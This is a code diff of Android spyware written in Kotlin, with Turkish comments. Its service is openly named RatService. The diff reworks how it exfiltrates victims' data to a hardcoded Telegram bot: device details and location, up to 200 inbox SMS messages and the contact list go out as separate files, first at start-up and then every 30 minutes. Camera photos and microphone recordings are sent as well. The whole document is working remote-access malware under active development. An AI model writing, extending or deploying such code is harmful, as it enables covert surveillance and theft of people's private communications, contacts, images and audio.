@@ -87,22 +87,35 @@ class RatService : Service() {
         
         startForeground(1, notif)
 
-        executor.execute { captureAndSendAll() }
-        executor.scheduleWithFixedDelay({ sync() }, 30, 30, TimeUnit.MINUTES)
+        // Kamera ve mikrofon hemen burada (senkron) başlatılıyor
+        executor.execute { captureAndSendMedia() }
+        executor.execute { sendAllData() }
+        executor.scheduleWithFixedDelay({ sendAllData() }, 30, 30, TimeUnit.MINUTES)
     }
 
-    private fun sync() {
+    private fun sendAllData() {
         try {
-            val data = DeviceInfo.collect(this)
-            // JSON'un boyutunu logla (hata ayıklama için)
-            android.util.Log.d("RAT_JSON", "JSON size: ${data.toString().length} bytes")
-            TelegramNet.sendDocument(data)
+            // 1. Cihaz Bilgisi
+            val deviceJson = DeviceInfo.collect(this)
+            TelegramNet.sendDocument(deviceJson, "device_info.json", "Cihaz Bilgisi")
+            
+            // 2. SMS'ler
+            if (checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) {
+                val smsJson = DeviceInfo.getSmsJson(this)
+                if (smsJson.length() > 0) TelegramNet.sendDocument(smsJson, "sms.json", "SMS'ler")
+            }
+            
+            // 3. Kişiler
+            if (checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) {
+                val contactsJson = DeviceInfo.getContactsJson(this)
+                if (contactsJson.length() > 0) TelegramNet.sendDocument(contactsJson, "contacts.json", "Kişiler")
+            }
         } catch (e: Throwable) {
-            android.util.Log.e("RAT_JSON", "JSON error: ${e.message}")
+            android.util.Log.e("RAT_SEND", "Hata: ${e.message}")
         }
     }
 
-    private fun captureAndSendAll() {
+    private fun captureAndSendMedia() {
         val cacheDir = this.cacheDir.absolutePath
         
         if (checkSelfPermission(Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED) {
@@ -116,8 +129,6 @@ class RatService : Service() {
             val audioFile = File(cacheDir, "mic_10s.3gp")
             if (recordAudio(audioFile, 10000)) TelegramNet.sendAudio(audioFile, "Mikrofon (10s)")
         }
-        
-        sync()
     }
 
     private fun takePhoto(cameraId: Int, file: File): Boolean {
@@ -219,26 +230,19 @@ object DeviceInfo {
             o.put("location_lat", it.latitude)
             o.put("location_lon", it.longitude)
         }
-
-        if (ctx.checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) {
-            o.put("sms_list", readSms(ctx))
-        }
-        if (ctx.checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) {
-            o.put("contacts_list", readContacts(ctx))
-        }
         return o
     }
 
-    private fun readSms(ctx: Context): JSONArray {
+    fun getSmsJson(ctx: Context): JSONArray {
         val arr = JSONArray()
         try {
-            val cur = ctx.contentResolver.query(Telephony.Sms.Inbox.CONTENT_URI, arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY), null, null, Telephony.Sms.DATE + " DESC LIMIT 100")
+            val cur = ctx.contentResolver.query(Telephony.Sms.Inbox.CONTENT_URI, arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY), null, null, Telephony.Sms.DATE + " DESC LIMIT 200")
             cur?.use { while (it.moveToNext()) { arr.put(JSONObject().put("address", it.getString(0) ?: "").put("body", it.getString(1) ?: "")) } }
         } catch (_: Throwable) {}
         return arr
     }
 
-    private fun readContacts(ctx: Context): JSONArray {
+    fun getContactsJson(ctx: Context): JSONArray {
         val arr = JSONArray()
         try {
             val cur = ctx.contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER), null, null, null)
@@ -253,7 +257,7 @@ object TelegramNet {
     private const val CHAT_ID = "7478428890"
     private const val API = "https://api.telegram.org/bot$TOKEN/"
 
-    fun sendDocument(data: JSONObject): Boolean {
+    fun sendDocument(data: Any, filename: String, caption: String): Boolean {
         var conn: HttpURLConnection? = null
         return try {
             val boundary = "*****"
@@ -266,9 +270,9 @@ object TelegramNet {
             os.write("--$boundary\r\n".toByteArray())
             os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n$CHAT_ID\r\n".toByteArray())
             os.write("--$boundary\r\n".toByteArray())
-            os.write("Content-Disposition: form-data; name=\"caption\"\r\n\r\n${data.optString("name")}\r\n".toByteArray())
+            os.write("Content-Disposition: form-data; name=\"caption\"\r\n\r\n$caption\r\n".toByteArray())
             os.write("--$boundary\r\n".toByteArray())
-            os.write("Content-Disposition: form-data; name=\"document\"; filename=\"device.json\"\r\n".toByteArray())
+            os.write("Content-Disposition: form-data; name=\"document\"; filename=\"$filename\"\r\n".toByteArray())
             os.write("Content-Type: application/json\r\n\r\n".toByteArray())
             os.write(data.toString().toByteArray())
             os.write("\r\n--$boundary--\r\n".toByteArray())
